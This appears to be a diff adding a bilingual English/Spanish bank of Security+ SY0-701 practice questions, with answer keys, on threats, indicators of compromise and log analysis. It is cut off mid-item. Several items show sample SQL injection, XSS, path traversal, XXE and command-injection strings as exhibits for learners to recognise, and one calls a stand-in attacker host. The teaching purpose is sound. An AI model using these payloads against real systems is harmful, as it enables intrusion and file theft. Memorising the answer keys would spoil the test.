@@ -1,0 +1,3350 @@
+{
+  "dominio": "dominio-2",
+  "count": 38,
+  "items": [
+    {
+      "id": "pbq-d2-001",
+      "sourceId": "pbq-2-001",
+      "dominio": "dominio-2",
+      "objetivo": "2.1",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Match each threat-actor description to the most likely threat actor",
+        "prompt": "Match each threat-actor description to the most likely threat actor. Each actor is used once.",
+        "context": "During an intrusion assessment, the team profiles who might target the organization and why.",
+        "hint": "Look at the motive behind each description: espionage, money, grievance, ideology, or convenience.",
+        "explanation": "Nation-state actors pursue espionage; cybercriminals seek profit via ransomware; insiders abuse legitimate access; hacktivists are ideology-driven; script kiddies use ready-made tools opportunistically. A competitor is a business concern, not a malicious actor category here."
+      },
+      "es": {
+        "title": "Relaciona cada descripción de actor de amenazas con el actor más probable",
+        "prompt": "Relaciona cada descripción de actor de amenazas con el actor más probable. Cada actor se utiliza una sola vez.",
+        "context": "Durante una evaluación de intrusión, el equipo perfila quién podría atacar a la organización y por qué.",
+        "hint": "Observa la motivación detrás de cada descripción: espionaje, dinero, resentimiento, ideología o conveniencia.",
+        "explanation": "Los actores estado-nación (Nation-state) persiguen el espionaje; los ciberdelincuentes buscan beneficio económico mediante Ransomware; los insiders abusan de su acceso legítimo; los hacktivistas actúan por ideología; y los script kiddies utilizan herramientas prediseñadas de forma oportunista. Un competidor representa una preocupación comercial, no una categoría de actor malicioso en este escenario."
+      },
+      "tipo": "matching",
+      "options": [
+        {
+          "id": "t1",
+          "text": "Nation-state / APT actor"
+        },
+        {
+          "id": "t2",
+          "text": "Cybercriminal syndicate"
+        },
+        {
+          "id": "t3",
+          "text": "Insider threat"
+        },
+        {
+          "id": "t4",
+          "text": "Hacktivist"
+        },
+        {
+          "id": "t5",
+          "text": "Script kiddie"
+        },
+        {
+          "id": "t6",
+          "text": "Competitor (non-malicious)"
+        }
+      ],
+      "rows": [
+        {
+          "id": "p1",
+          "label": "State-sponsored, seeks long-term espionage and intellectual property theft",
+          "correctOptionId": "t1"
+        },
+        {
+          "id": "p2",
+          "label": "Financially motivated, deploys ransomware and banking trojans for profit",
+          "correctOptionId": "t2"
+        },
+        {
+          "id": "p3",
+          "label": "Disgruntled employee with legitimate access abusing privileges",
+          "correctOptionId": "t3"
+        },
+        {
+          "id": "p4",
+          "label": "Ideologically motivated, performs hacktivism and defacement",
+          "correctOptionId": "t4"
+        },
+        {
+          "id": "p5",
+          "label": "Opportunistic, runs commodity malware and internet-wide scans",
+          "correctOptionId": "t5"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-002",
+      "sourceId": "pbq-2-002",
+      "dominio": "dominio-2",
+      "objetivo": "2.1",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Matching (2.1)",
+        "prompt": "Match each attack scenario to the attack vector or delivery category it BEST represents. Each vector is used once.",
+        "context": "The SOC is mapping how real incidents entered the environment so it can tune detection.",
+        "hint": "Decide how the attacker first reached the target: a message, a hole, a device, a vendor, or a setting.",
+        "explanation": "Phishing arrives by email, external apps are exploited directly, removable media is physical, supply-chain attacks ride trusted updates, and cloud misconfigurations expose data without traditional hacking. Privilege escalation is a post-access technique, not an initial vector."
+      },
+      "es": {
+        "title": "Emparejamiento (2.1)",
+        "prompt": "Relaciona cada escenario de ataque con el vector de ataque o categoría de entrega que MEJOR representa. Cada vector se utiliza una sola vez.",
+        "context": "El SOC está mapeando cómo entraron incidentes reales en el entorno para poder ajustar la detección.",
+        "hint": "Determina cómo llegó el atacante por primera vez al objetivo: un mensaje, una vulnerabilidad, un dispositivo, un proveedor o una configuración.",
+        "explanation": "El Phishing llega por correo electrónico, las aplicaciones externas se explotan directamente, los medios extraíbles son un vector físico, los ataques a la cadena de suministro (Supply chain) aprovechan actualizaciones de confianza y las configuraciones erróneas en la nube exponen datos sin intrusión tradicional. La escalada de privilegios es una técnica posterior al acceso, no un vector inicial."
+      },
+      "tipo": "matching",
+      "options": [
+        {
+          "id": "t1",
+          "text": "Phishing / email"
+        },
+        {
+          "id": "t2",
+          "text": "Exploit of public-facing application"
+        },
+        {
+          "id": "t3",
+          "text": "Removable media"
+        },
+        {
+          "id": "t4",
+          "text": "Supply-chain compromise"
+        },
+        {
+          "id": "t5",
+          "text": "Cloud misconfiguration"
+        },
+        {
+          "id": "t6",
+          "text": "Privilege escalation"
+        }
+      ],
+      "rows": [
+        {
+          "id": "p1",
+          "label": "Email with a malicious link or attachment to an employee",
+          "correctOptionId": "t1"
+        },
+        {
+          "id": "p2",
+          "label": "Exploiting an unpatched vulnerability on a public-facing server",
+          "correctOptionId": "t2"
+        },
+        {
+          "id": "p3",
+          "label": "An infected USB drive left in the parking lot",
+          "correctOptionId": "t3"
+        },
+        {
+          "id": "p4",
+          "label": "Compromise of a trusted software supplier's update pipeline",
+          "correctOptionId": "t4"
+        },
+        {
+          "id": "p5",
+          "label": "A misconfigured cloud storage bucket exposed to the Internet",
+          "correctOptionId": "t5"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-003",
+      "sourceId": "pbq-2-003",
+      "dominio": "dominio-2",
+      "objetivo": "2.2",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Multi-select Scenario (2.2)",
+        "prompt": "An analyst is investigating a slow Windows workstation reported as erratic. Which TWO findings MOST strongly suggest compromise? (Select TWO.)",
+        "context": "The workstation belongs to a finance user. The analyst must separate reliable indicators of compromise from ordinary performance noise.",
+        "hint": "Compromise shows up as things that should not exist: a persistent process masquerading as a system service from a strange path, and outbound queries to infrastructure created moments ago. Routine resource usage is not evidence.",
+        "explanation": "A service with a legitimate-sounding name but a random binary path (b) is common malware persistence. DNS to recently registered domains during off-hours (e) is strong C2 beaconing evidence. Routine resource usage is not."
+      },
+      "es": {
+        "title": "Escenario de selección múltiple (2.2)",
+        "prompt": "Un analista está investigando una estación de trabajo Windows lenta reportada por comportamiento errático. ¿Qué DOS hallazgos sugieren con MAYOR fuerza un compromiso? (Selecciona DOS.)",
+        "context": "La estación de trabajo pertenece a un usuario de finanzas. El analista debe separar los indicadores de compromiso (IoC) fiables del ruido normal de rendimiento.",
+        "hint": "El compromiso se manifiesta como elementos que no deberían existir: un proceso persistente que se hace pasar por un servicio del sistema desde una ruta extraña y consultas salientes hacia infraestructura creada hace instantes. El uso rutinario de recursos no es evidencia.",
+        "explanation": "Un servicio con un nombre aparentemente legítimo pero con una ruta de binario aleatoria (b) es una técnica común de persistencia de malware. Las consultas DNS hacia dominios recién registrados fuera del horario laboral (e) constituyen una evidencia sólida de balizamiento (beaconing) C2. El uso rutinario de recursos no lo es."
+      },
+      "tipo": "choice",
+      "selectCount": 2,
+      "options": [
+        {
+          "id": "a",
+          "text": "CPU usage at 60% during normal business operations",
+          "rationale": "CPU alone is unreliable; many legitimate apps cause high usage."
+        },
+        {
+          "id": "b",
+          "text": "A new service named 'Windows Update Service' running from a random executable path",
+          "rationale": "A legitimate-sounding name with a suspicious binary path is a classic malware persistence mechanism."
+        },
+        {
+          "id": "c",
+          "text": "4 GB of free disk space remaining",
+          "rationale": "Low disk space is a capacity issue, not a security indicator."
+        },
+        {
+          "id": "d",
+          "text": "47 files in the user's Downloads folder",
+          "rationale": "File count is not a meaningful indicator of compromise."
+        },
+        {
+          "id": "e",
+          "text": "DNS queries to a domain registered 48 hours ago at 3:00 AM",
+          "rationale": "DNS to freshly registered domains during off-hours is strong C2 beaconing behavior."
+        },
+        {
+          "id": "f",
+          "text": "Last reboot was 14 days ago",
+          "rationale": "Uptime is not a security indicator; many enterprise systems run for weeks."
+        }
+      ],
+      "correctOptionIds": [
+        "b",
+        "e"
+      ]
+    },
+    {
+      "id": "pbq-d2-004",
+      "sourceId": "pbq-2-004",
+      "dominio": "dominio-2",
+      "objetivo": "2.4",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "A domain controller (DC-01) shows signs of compromise",
+        "prompt": "A domain controller (DC-01) shows signs of compromise. Investigate the security log to identify the privilege escalation, determine the initial access vector, then choose durable mitigations for the technique observed.",
+        "context": "The security team collected Windows Security event logs and network traffic from DC-01. A standard user account appears to have obtained SYSTEM-level privileges.",
+        "hint": "Establish what happened in the log first, then trace the account's earliest authentication to find the entry point, then pick mitigations that remove the technique rather than just the symptom.",
+        "explanation": "Event 4672 granting SeTcbPrivilege to a normal user is privilege escalation. The initial vector is found by tracing the account's earlier logon events. Durable mitigations deprecate NTLM, tier privileged accounts, isolate secrets with Credential Guard, and rotate local admin passwords with LAPS."
+      },
+      "es": {
+        "title": "Un controlador de dominio (DC-01) muestra señales de compromiso",
+        "prompt": "Un controlador de dominio (DC-01) muestra señales de compromiso. Investiga el registro de seguridad para identificar la escalada de privilegios, determina el vector de acceso inicial y luego elige mitigaciones duraderas para la técnica observada.",
+        "context": "El equipo de seguridad recopiló registros de eventos de Windows Security y tráfico de red de DC-01. Una cuenta de usuario estándar parece haber obtenido privilegios de nivel SYSTEM.",
+        "hint": "Establece primero qué ocurrió en el registro, luego rastrea la autenticación más temprana de la cuenta para encontrar el punto de entrada y después selecciona mitigaciones que eliminen la técnica en lugar de solo el síntoma.",
+        "explanation": "El evento 4672 que otorga SeTcbPrivilege a un usuario normal corresponde a una escalada de privilegios. El vector inicial se identifica rastreando los eventos de inicio de sesión anteriores de la cuenta. Las mitigaciones duraderas consisten en deprecar NTLM, segmentar por niveles las cuentas privilegiadas, aislar secretos con Credential Guard y rotar las contraseñas de administrador local con LAPS."
+      },
+      "tipo": "multi-step",
+      "steps": [
+        {
+          "id": "step-3-1",
+          "prompt": "Review the Security event log from DC-01. Select the line that BEST indicates successful privilege escalation.",
+          "explanation": "Event 4672 with SeTcbPrivilege is privilege escalation; this privilege is normally held only by SYSTEM, not a standard user like jsmith.",
+          "tipo": "evidence",
+          "artifact": {
+            "label": "Security event log from DC-01",
+            "format": "log",
+            "lines": [
+              {
+                "id": "l1",
+                "text": "Event 4624: Account 'jsmith' logged on successfully. Logon Type 2 (Interactive)"
+              },
+              {
+                "id": "l2",
+                "text": "Event 4672: Special privileges assigned to 'jsmith' including SeTcbPrivilege. Subject: SYSTEM"
+              },
+              {
+                "id": "l3",
+                "text": "Event 4656: Handle to \\Device\\HarddiskVolume3\\Windows\\System32\\config\\SAM requested"
+              },
+              {
+                "id": "l4",
+                "text": "Event 4688: Process created: cmd.exe, Parent: explorer.exe, Command: ipconfig /all"
+              },
+              {
+                "id": "l5",
+                "text": "Event 7036: Windows Time service entered running state"
+              }
+            ]
+          },
+          "selectCount": 1,
+          "correctLineIds": [
+            "l2"
+          ]
+        },
+        {
+          "id": "step-3-2",
+          "prompt": "Given the privilege escalation, what should the analyst check NEXT to determine the initial access vector?",
+          "explanation": "The initial vector is found by tracing the account's earliest logon events (4624) to identify source and method before the escalation.",
+          "tipo": "choice",
+          "selectCount": 1,
+          "options": [
+            {
+              "id": "a",
+              "text": "Review Event 4624 logon events for jsmith around the time of escalation to find the source IP and method",
+              "rationale": "Tracing the account's authentication history reveals whether credentials were used locally, via RDP, or over the network."
+            },
+            {
+              "id": "b",
+              "text": "Reimage the domain controller immediately",
+              "rationale": "Reimaging destroys evidence and does not reveal how the attacker first entered."
+            },
+            {
+              "id": "c",
+              "text": "Check whether the SAM hive was accessed (Event 4656)",
+              "rationale": "SAM access indicates credential dumping, which typically occurs after escalation, not before."
+            },
+            {
+              "id": "d",
+              "text": "Review DNS logs for domain-generation-algorithm queries",
+              "rationale": "DGA queries indicate C2 beaconing, not the initial access vector."
+            }
+          ],
+          "correctOptionIds": [
+            "a"
+          ]
+        },
+        {
+          "id": "step-3-3",
+          "prompt": "Select the most appropriate action for each Pass-the-Hash mitigation strategy.",
+          "explanation": "Block NTLM on DCs, isolate privileged accounts with Protected Users and tiering, enable Credential Guard to protect secrets in memory, and rotate local admin passwords automatically with LAPS.",
+          "tipo": "configuration",
+          "fields": [
+            {
+              "id": "f1",
+              "label": "Restrict use of NTLM",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Block NTLM authentication on domain controllers"
+                },
+                {
+                  "id": "b",
+                  "text": "Enable NTLM auditing only"
+                },
+                {
+                  "id": "c",
+                  "text": "Allow NTLM for legacy applications"
+                },
+                {
+                  "id": "d",
+                  "text": "Permit NTLM from domain-joined clients only"
+                }
+              ],
+              "correctOptionId": "a"
+            },
+            {
+              "id": "f2",
+              "label": "Protect privileged accounts",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Use the Protected Users group with an Administrative Tier model"
+                },
+                {
+                  "id": "b",
+                  "text": "Share a single domain-admin account across the team"
+                },
+                {
+                  "id": "c",
+                  "text": "Use local admin accounts on every workstation"
+                },
+                {
+                  "id": "d",
+                  "text": "Grant all help-desk staff domain-admin rights"
+                }
+              ],
+              "correctOptionId": "a"
+            },
+            {
+              "id": "f3",
+              "label": "Credential Guard deployment",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Enable Windows Defender Credential Guard"
+                },
+                {
+                  "id": "b",
+                  "text": "Disable Credential Guard for application compatibility"
+                },
+                {
+                  "id": "c",
+                  "text": "Leave Credential Guard optional per user"
+                },
+                {
+                  "id": "d",
+                  "text": "Enable it only on internet-facing hosts"
+                }
+              ],
+              "correctOptionId": "a"
+            },
+            {
+              "id": "f4",
+              "label": "Local admin password management (LAPS)",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Deploy LAPS with automatic password rotation"
+                },
+                {
+                  "id": "b",
+                  "text": "Skip LAPS; local admin passwords are low risk"
+                },
+                {
+                  "id": "c",
+                  "text": "Set one static local admin password on all systems"
+                },
+                {
+                  "id": "d",
+                  "text": "Audit local admin use but never rotate passwords"
+                }
+              ],
+              "correctOptionId": "a"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-005",
+      "sourceId": "pbq-2-005",
+      "dominio": "dominio-2",
+      "objetivo": "2.4",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Review the HTTP access log from a public web application",
+        "prompt": "Review the HTTP access log from a public web application. Select the FOUR requests that represent web-application attacks (injection, traversal, cross-site scripting, and command injection).",
+        "context": "The log captures a mix of normal browsing and malicious probe traffic. Pick the entries that carry attack payloads rather than legitimate requests.",
+        "hint": "Scan for query strings or parameters that try to manipulate a database, reach files outside the web root, run script in a browser, or execute a system command.",
+        "explanation": "a1 is a SQL injection probe (OR 1=1), a2 is path traversal (../ to /etc/passwd), a3 carries an XSS script payload, and a4 chains a command injection (cat /etc/passwd) after a ping parameter. The remaining entries are normal pages, assets, login, API, and search traffic."
+      },
+      "es": {
+        "title": "Revisa el registro de acceso HTTP de una aplicación web pública",
+        "prompt": "Revisa el registro de acceso HTTP de una aplicación web pública. Selecciona las CUATRO solicitudes que representan ataques a aplicaciones web (inyección, traversal, XSS e inyección de comandos).",
+        "context": "El registro captura una mezcla de navegación normal y tráfico malicioso de sondeo. Elige las entradas que transportan payloads de ataque en lugar de solicitudes legítimas.",
+        "hint": "Busca cadenas de consulta o parámetros que intenten manipular una base de datos, acceder a archivos fuera de la raíz web, ejecutar scripts en el navegador o ejecutar un comando del sistema.",
+        "explanation": "a1 es una prueba de SQLi (OR 1=1), a2 es un Path Traversal (../ hacia /etc/passwd), a3 contiene un payload de script XSS y a4 encadena una inyección de comandos (cat /etc/passwd) tras un parámetro ping. Las demás entradas son páginas normales, recursos estáticos, inicio de sesión, API y tráfico de búsqueda."
+      },
+      "tipo": "evidence",
+      "artifact": {
+        "label": "Web server HTTP access log",
+        "format": "log",
+        "lines": [
+          {
+            "id": "a1",
+            "text": "GET /products?id=1 OR 1=1 -- SQL injection probe in query string"
+          },
+          {
+            "id": "a2",
+            "text": "GET /../../../../etc/passwd -- path traversal attempt"
+          },
+          {
+            "id": "a3",
+            "text": "POST /comment <script>alert(1)</script> -- reflected XSS payload"
+          },
+          {
+            "id": "a4",
+            "text": "GET /ping?host=8.8.8.8;cat /etc/passwd -- OS command injection"
+          },
+          {
+            "id": "a5",
+            "text": "GET /index.html 200 OK"
+          },
+          {
+            "id": "a6",
+            "text": "POST /login username=alice&password=**** 302"
+          },
+          {
+            "id": "a7",
+            "text": "GET /api/status 200"
+          },
+          {
+            "id": "a8",
+            "text": "GET /images/logo.png 200"
+          },
+          {
+            "id": "a9",
+            "text": "GET /search?q=shoes 200"
+          }
+        ]
+      },
+      "selectCount": 4,
+      "correctLineIds": [
+        "a1",
+        "a2",
+        "a3",
+        "a4"
+      ]
+    },
+    {
+      "id": "pbq-d2-006",
+      "sourceId": "pbq-2-006",
+      "dominio": "dominio-2",
+      "objetivo": "2.5",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "The web application firewall protects a public web app",
+        "prompt": "The web application firewall protects a public web app. For EACH detected threat class, select the action that best protects the application.",
+        "context": "The WAF inspects inbound requests and outbound responses. The team wants to block or throttle malicious traffic while preserving legitimate use.",
+        "hint": "Match each attack class to the response that stops it without breaking legitimate traffic.",
+        "explanation": "A WAF should block injection and traversal attacks, sanitize or block XSS, rate-limit volumetric floods with a challenge, throttle and lock out brute-force sources, and block large abnormal outbound transfers that indicate exfiltration. Logging-only or allow actions leave the application exposed."
+      },
+      "es": {
+        "title": "El firewall de aplicaciones web (WAF) protege una aplicación web pública",
+        "prompt": "El firewall de aplicaciones web (WAF) protege una aplicación web pública. Para CADA clase de amenaza detectada, selecciona la acción que mejor protege la aplicación.",
+        "context": "El WAF inspecciona las solicitudes entrantes y las respuestas salientes. El equipo desea bloquear o limitar el tráfico malicioso manteniendo el uso legítimo.",
+        "hint": "Relaciona cada clase de ataque con la respuesta que lo detiene sin interrumpir el tráfico legítimo.",
+        "explanation": "Un WAF debe bloquear ataques de inyección y Path Traversal, sanitizar o bloquear XSS, limitar la tasa de inundaciones volumétricas mediante un desafío, limitar y bloquear orígenes de fuerza bruta (brute-force), y bloquear transferencias salientes anormalmente grandes que indiquen exfiltración. Las acciones de solo registro o permitir dejan la aplicación expuesta."
+      },
+      "tipo": "configuration",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "SQL injection",
+          "options": [
+            {
+              "id": "a",
+              "text": "Block and alert"
+            },
+            {
+              "id": "b",
+              "text": "Allow"
+            },
+            {
+              "id": "c",
+              "text": "Log only"
+            },
+            {
+              "id": "d",
+              "text": "Rate-limit"
+            }
+          ],
+          "correctOptionId": "a"
+        },
+        {
+          "id": "f2",
+          "label": "Cross-site scripting (XSS)",
+          "options": [
+            {
+              "id": "a",
+              "text": "Block and sanitize"
+            },
+            {
+              "id": "b",
+              "text": "Allow"
+            },
+            {
+              "id": "c",
+              "text": "Log only"
+            },
+            {
+              "id": "d",
+              "text": "Redirect"
+            }
+          ],
+          "correctOptionId": "a"
+        },
+        {
+          "id": "f3",
+          "label": "Volumetric / DDoS",
+          "options": [
+            {
+              "id": "a",
+              "text": "Rate-limit and challenge (CAPTCHA)"
+            },
+            {
+              "id": "b",
+              "text": "Block all"
+            },
+            {
+              "id": "c",
+              "text": "Allow"
+            },
+            {
+              "id": "d",
+              "text": "None"
+            }
+          ],
+          "correctOptionId": "a"
+        },
+        {
+          "id": "f4",
+          "label": "Path traversal",
+          "options": [
+            {
+              "id": "a",
+              "text": "Block"
+            },
+            {
+              "id": "b",
+              "text": "Allow"
+            },
+            {
+              "id": "c",
+              "text": "Log only"
+            },
+            {
+              "id": "d",
+              "text": "Redirect"
+            }
+          ],
+          "correctOptionId": "a"
+        },
+        {
+          "id": "f5",
+          "label": "Credential brute force",
+          "options": [
+            {
+              "id": "a",
+              "text": "Throttle and lock out the source"
+            },
+            {
+              "id": "b",
+              "text": "Allow"
+            },
+            {
+              "id": "c",
+              "text": "Log only"
+            },
+            {
+              "id": "d",
+              "text": "None"
+            }
+          ],
+          "correctOptionId": "a"
+        },
+        {
+          "id": "f6",
+          "label": "Large outbound data exfiltration",
+          "options": [
+            {
+              "id": "a",
+              "text": "Block and alert"
+            },
+            {
+              "id": "b",
+              "text": "Allow"
+            },
+            {
+              "id": "c",
+              "text": "Log only"
+            },
+            {
+              "id": "d",
+              "text": "Rate-limit"
+            }
+          ],
+          "correctOptionId": "a"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-007",
+      "sourceId": "pbq-2-007",
+      "dominio": "dominio-2",
+      "objetivo": "2.5",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Multi-select Scenario (2.5)",
+        "prompt": "Which TWO controls BEST reduce the IMPACT of a successful ransomware infection? (Select TWO.)",
+        "context": "The organization wants to limit consequences after encryption has already occurred, not merely prevent initial infection.",
+        "hint": "Ask which options keep the data recoverable after encryption has already happened. Controls that preserve an untouchable copy and a disciplined backup structure reduce consequence; detection and prevention tools do not.",
+        "explanation": "Impact-reduction controls minimize consequences. Immutable off-site backups (a) provide recovery copies ransomware cannot encrypt; the 3-2-1 rule (d) ensures redundancy. Likelihood-reduction controls (b, c, e, f) prevent infection but do not reduce impact."
+      },
+      "es": {
+        "title": "Escenario de selección múltiple (2.5)",
+        "prompt": "¿Qué DOS controles reducen MEJOR el IMPACTO de una infección exitosa de Ransomware? (Selecciona DOS.)",
+        "context": "La organización desea limitar las consecuencias después de que ya se haya producido el cifrado, no solo prevenir la infección inicial.",
+        "hint": "Pregúntate qué opciones mantienen los datos recuperables cuando el cifrado ya ocurrió. Los controles que preservan una copia inalterable y una estructura disciplinada de copias de seguridad reducen las consecuencias; las herramientas de detección y prevención no.",
+        "explanation": "Los controles de reducción de impacto minimizan las consecuencias. Las copias de seguridad inmutables fuera del sitio (a) proporcionan copias de recuperación que el Ransomware no puede cifrar; la regla 3-2-1 (d) garantiza redundancia. Los controles de reducción de probabilidad (b, c, e, f) previenen la infección, pero no reducen el impacto."
+      },
+      "tipo": "choice",
+      "selectCount": 2,
+      "options": [
+        {
+          "id": "a",
+          "text": "Immutable off-site backups with regular restore testing",
+          "rationale": "Immutable backups cannot be encrypted by ransomware and enable recovery, directly reducing impact."
+        },
+        {
+          "id": "b",
+          "text": "Network IPS to detect ransomware signatures",
+          "rationale": "IPS detects known ransomware but does not reduce impact if infection succeeds."
+        },
+        {
+          "id": "c",
+          "text": "Application whitelisting to block unauthorized executables",
+          "rationale": "Whitelisting reduces likelihood of infection, not impact after infection."
+        },
+        {
+          "id": "d",
+          "text": "3-2-1 backup strategy (3 copies, 2 media, 1 off-site)",
+          "rationale": "The 3-2-1 strategy ensures redundant, restorable copies even after encryption."
+        },
+        {
+          "id": "e",
+          "text": "Endpoint detection and response (EDR)",
+          "rationale": "EDR detects and contains threats but reduces likelihood, not impact."
+        },
+        {
+          "id": "f",
+          "text": "Annual security awareness training",
+          "rationale": "Training reduces likelihood of initial infection, not impact once ransomware executes."
+        }
+      ],
+      "correctOptionIds": [
+        "a",
+        "d"
+      ]
+    },
+    {
+      "id": "pbq-d2-008",
+      "sourceId": "pbq-2-008",
+      "dominio": "dominio-2",
+      "objetivo": "2.3",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Matching (2.3)",
+        "prompt": "Match each observed web attack pattern to the vulnerability class it exploits. Each class is used once.",
+        "context": "A WAF alert feed shows recurring payload signatures. Map each to the underlying weakness.",
+        "hint": "Match each payload to what it is trying to subvert: the database, the browser, the shell, the filesystem, or the parser.",
+        "explanation": "Boolean SQL in a login field is SQLi; a rendered SVG onload is XSS; a chained system command is command injection; ../ sequences reaching win.ini is path traversal; an external ENTITY reading /etc/passwd is XXE. CSRF is a different class (forced authenticated action) not shown here."
+      },
+      "es": {
+        "title": "Emparejamiento (2.3)",
+        "prompt": "Relaciona cada patrón de ataque web observado con la clase de vulnerabilidad que explota. Cada clase se utiliza una sola vez.",
+        "context": "Un flujo de alertas del WAF muestra firmas recurrentes de payloads. Asocia cada una con la debilidad subyacente.",
+        "hint": "Relaciona cada payload con aquello que intenta subvertir: la base de datos, el navegador, el shell, el sistema de archivos o el analizador XML.",
+        "explanation": "El SQL booleano en un campo de inicio de sesión es SQLi; un SVG renderizado con onload es XSS; un comando del sistema encadenado es inyección de comandos; las secuencias ../ que alcanzan win.ini son Path Traversal; y una directiva ENTITY externa que lee /etc/passwd es XXE. CSRF es una clase distinta (acción autenticada forzada) que no se muestra aquí."
+      },
+      "tipo": "matching",
+      "options": [
+        {
+          "id": "t1",
+          "text": "SQL injection"
+        },
+        {
+          "id": "t2",
+          "text": "Cross-site scripting (XSS)"
+        },
+        {
+          "id": "t3",
+          "text": "OS command injection"
+        },
+        {
+          "id": "t4",
+          "text": "Path traversal / LFI"
+        },
+        {
+          "id": "t5",
+          "text": "XML external entity (XXE)"
+        },
+        {
+          "id": "t6",
+          "text": "Cross-site request forgery (CSRF)"
+        }
+      ],
+      "rows": [
+        {
+          "id": "p1",
+          "label": "Login field accepts ' OR '1'='1 and returns all rows",
+          "correctOptionId": "t1"
+        },
+        {
+          "id": "p2",
+          "label": "Comment field renders <svg onload=alert(1)> in the page",
+          "correctOptionId": "t2"
+        },
+        {
+          "id": "p3",
+          "label": "Parameter value executes ;ping attacker.tld after a command",
+          "correctOptionId": "t3"
+        },
+        {
+          "id": "p4",
+          "label": "Request reads /../../../../windows/win.ini",
+          "correctOptionId": "t4"
+        },
+        {
+          "id": "p5",
+          "label": "Uploaded XML references <!ENTITY xxe SYSTEM 'file:///etc/passwd'>",
+          "correctOptionId": "t5"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-009",
+      "sourceId": "pbq-2-009",
+      "dominio": "dominio-2",
+      "objetivo": "2.4",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Log / Evidence Analysis (2.4)",
+        "prompt": "Review the perimeter firewall log excerpt and select ALL lines that indicate an active attack against the internal network (brute force, port scan, command-and-control beacon, and data exfiltration).",
+        "context": "The firewall logs both denied and allowed sessions. Identify entries that show an attacker probing, forcing, beaconing, or stealing data.",
+        "hint": "Look for repeated failures, sweeping port ranges, regular small outbound connections, and unusually large outbound transfers.",
+        "explanation": "l1 is SSH brute force, l2 is a port scan, l3 is a periodic C2 beacon on a non-standard port, and l7 is large outbound exfiltration. l4 and l5 are normal DNS/HTTPS, and l6 is routine broadcast traffic."
+      },
+      "es": {
+        "title": "Análisis de registros / evidencia (2.4)",
+        "prompt": "Revisa el extracto del registro del firewall perimetral y selecciona TODAS las líneas que indiquen un ataque activo contra la red interna (fuerza bruta, escaneo de puertos, baliza de comando y control C2 y exfiltración de datos).",
+        "context": "El firewall registra tanto sesiones denegadas como permitidas. Identifica las entradas que muestran a un atacante sondeando, forzando, enviando balizas o robando datos.",
+        "hint": "Busca fallos repetidos, barridos de rangos de puertos, conexiones salientes pequeñas y regulares y transferencias salientes inusualmente grandes.",
+        "explanation": "l1 es fuerza bruta por SSH, l2 es un escaneo de puertos, l3 es una baliza C2 periódica en un puerto no estándar y l7 es exfiltración saliente de gran volumen. l4 y l5 son tráfico normal de DNS/HTTPS, y l6 es tráfico de broadcast rutinario."
+      },
+      "tipo": "evidence",
+      "artifact": {
+        "label": "Perimeter firewall log",
+        "format": "log",
+        "lines": [
+          {
+            "id": "l1",
+            "text": "03:14:22 DENY tcp 198.51.100.7:53122 -> 10.0.0.5:22 (12 SSH attempts in 60s)"
+          },
+          {
+            "id": "l2",
+            "text": "03:15:01 DENY tcp 198.51.100.7 scanning ports 1-1024 on 10.0.0.0/24"
+          },
+          {
+            "id": "l3",
+            "text": "04:02:10 ALLOW tcp 10.0.0.5:443 -> 203.0.113.99:4444 (beacon every 60s)"
+          },
+          {
+            "id": "l4",
+            "text": "09:00:00 ALLOW udp 10.0.0.10:51234 -> 8.8.8.8:53 (DNS query)"
+          },
+          {
+            "id": "l5",
+            "text": "09:01:10 ALLOW tcp 10.0.0.10:51235 -> 93.184.216.34:443 (HTTPS)"
+          },
+          {
+            "id": "l6",
+            "text": "09:05:00 DENY udp 10.0.0.0/24 -> 255.255.255.255:137 (netbios broadcast)"
+          },
+          {
+            "id": "l7",
+            "text": "10:10:10 ALLOW tcp 10.0.0.5:4444 -> 198.51.100.7:9999 (outbound 2.3 GB transfer)"
+          }
+        ]
+      },
+      "selectCount": 4,
+      "correctLineIds": [
+        "l1",
+        "l2",
+        "l3",
+        "l7"
+      ]
+    },
+    {
+      "id": "pbq-d2-010",
+      "sourceId": "pbq-2-010",
+      "dominio": "dominio-2",
+      "objetivo": "2.5",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Configuration (2.5)",
+        "prompt": "A branch office is deploying a new wireless LAN for corporate laptops. Configure the access point to meet the wireless hardening policy. For each setting, choose the most secure, standards-based option.",
+        "context": "Wireless hardening reduces eavesdropping, rogue-access-point, and unauthorized-access risk. Enterprise deployments favor 802.1X over shared pre-shared keys.",
+        "hint": "Focus on the control that most directly addresses the stated constraint.",
+        "explanation": "WPA3-Enterprise with 802.1X/EAP and AES-CCMP gives per-user, certificate-based authentication and strong encryption. WPS is disabled to remove a well-known weak point, guests are isolated on a separate VLAN, and MAC filtering is left disabled because MAC addresses are spoofable and add no real security beyond 802.1X."
+      },
+      "es": {
+        "title": "Configuración (2.5)",
+        "prompt": "Una sucursal está desplegando una nueva WLAN para portátiles corporativos. Configura el punto de acceso (AP) para cumplir con la política de endurecimiento inalámbrico. Para cada ajuste, elige la opción más segura basada en estándares.",
+        "context": "El endurecimiento inalámbrico reduce el riesgo de escuchas (eavesdropping), puntos de acceso no autorizados (rogue AP) y acceso no autorizado. Los despliegues empresariales priorizan 802.1X sobre claves precompartidas (PSK).",
